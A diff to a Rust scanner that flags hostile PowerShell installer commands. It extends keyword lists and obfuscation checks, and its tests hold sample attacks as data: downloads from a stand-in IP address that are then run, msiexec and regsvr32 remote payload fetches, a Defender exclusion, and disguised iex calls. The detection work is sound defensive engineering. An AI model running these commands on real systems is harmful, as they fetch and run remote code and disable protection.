@@ -419,12 +419,25 @@ fn decode_command(w: &str) -> Option<String> {
 /// fetching, running text, loading code into memory, silencing Defender, or hiding once more.
 fn hidden_script(script: &str) -> bool {
     let s = script.to_lowercase();
-    let words = ["invoke-expression", "frombase64string", "-encodedcommand", "reflection.assembly", "assembly]::load", "add-mppreference", "set-mppreference", "tcpclient", "virtualalloc", "getdelegateforfunctionpointer", "[char]", "mshta"];
-    let runs_text = s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| w == "iex");
-    // Names cut in pieces so that no scanner reads them: 'i'+'ex', i`e`x.
-    let cut = s.matches("'+'").count() >= 3 || s.matches('`').count() >= 10;
-    let fetches = (DOWNLOADS.iter().any(|k| s.contains(k)) || s.contains("irm ")) && !(has_web_address(&s) && only_official_sites(&s));
-    runs_text || cut || fetches || words.iter().any(|w| s.contains(w))
+    let words = [
+        "invoke-expression", "frombase64string", "-encodedcommand", "reflection.assembly", "assembly]::load", "add-mppreference", "set-mppreference",
+        "tcpclient", "virtualalloc", "getdelegateforfunctionpointer", "[char]", "mshta", "scriptblock]::create", "-join''", "-join ''",
+    ];
+    let runs_text = s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| matches!(w, "iex" | "irm" | "iwr"));
+    // Names cut in pieces so that no scanner reads them: 'i'+'ex', i`e`x, "{1}{0}"-f'ex','i'.
+    let shuffled = s.match_indices("}{").any(|(i, _)| {
+        let digit = |at: Option<&u8>| at.filter(|c| c.is_ascii_digit()).copied();
+        matches!((digit(s.as_bytes().get(i.wrapping_sub(1))), digit(s.as_bytes().get(i + 2))), (Some(a), Some(b)) if a > b)
+    });
+    let cut = shuffled || s.matches("'+'").count() >= 3 || s.matches('`').count() >= 10;
+    // Whatever fetches it: an address nobody was shown, or a program on a computer without a name.
+    let web = has_web_address(&s) && !only_official_sites(&s);
+    let share = s.match_indices("\\\\").any(|(i, _)| {
+        let host = s[i + 2..].split(['\\', '\'', '"', ' ', '@']).next().unwrap_or("");
+        host.split('.').count() == 4 && host.split('.').all(|p| p.parse::<u8>().is_ok())
+    });
+    let fetches = DOWNLOADS.iter().any(|k| s.contains(k)) && !(has_web_address(&s) && !web);
+    runs_text || cut || web || share || fetches || words.iter().any(|w| s.contains(w))
 }
 
 /// `-enc` and its short forms followed by base64.
@@ -815,7 +828,15 @@ pub(crate) mod tests {
         };
         let cleanup = "$ErrorActionPreference = 'Stop'\nfunction Log($msg) { Write-Output ('cleanup: ' + $msg) }\n$d = [Environment]::GetFolderPath('CommonApplicationData')\nif (Test-Path $d) { Remove-Item (Join-Path $d 'App') -Recurse }";
         assert!(installer_command(&encode(cleanup)).is_empty());
-        for bad in ["$c = New-Object Net.WebClient; $c.DownloadFile('http://203.0.113.9/a.exe', 'a.exe')", "# dọn dẹp thư mục tạm\niex $env:X", "Add-MpPreference -ExclusionPath C:\\", "&('i'+'e'+'x'+'') $a"] {
+        assert!(installer_command(&encode("Write-Output 'Please confirm the folder {0}{1}'; Remove-Item C:\\ProgramData\\App")).is_empty());
+        for bad in ["$c = New-Object Net.WebClient; $c.DownloadFile('http://203.0.113.9/a.exe', 'a.exe')", "# dọn dẹp thư mục tạm\niex $env:X", "Add-MpPreference -ExclusionPath C:\\",
+            "msiexec /i http://203.0.113.9/a.msi /qn",
+            "regsvr32 /s /n /u /i:http://203.0.113.9/a.sct scrobj.dll",
+            "$r=[Net.WebRequest]::Create('http://203.0.113.9/a').GetResponse(); &([scriptblock]::Create($t))",
+            "$c=New-Object System.Net.Http.HttpClient; $b=$c.GetByteArrayAsync('http://203.0.113.9/a.exe').Result; Start-Process a.exe",
+            "Start-Process '\\\\203.0.113.9\\share\\a.exe'",
+            "&($env:ComSpec[4,26,25]-join'') ((New-Object (\"{1}{0}\"-f'.WebClient','Net')))",
+            "&('i'+'e'+'x'+'') $a"] {
             assert_eq!(rules(installer_command(&encode(bad))), ["builtin.installer_fetches_code"], "{bad}");
         }
         for ok in ["MobaXterm.exe -e http://curl.example/page \"curl support\" cmd /c start", "powershell.exe -e C:\\ProgramFilesAppSetup", "msiexec /i a.msi HOMEPAGE=http://a.example/x.exe curl "] {
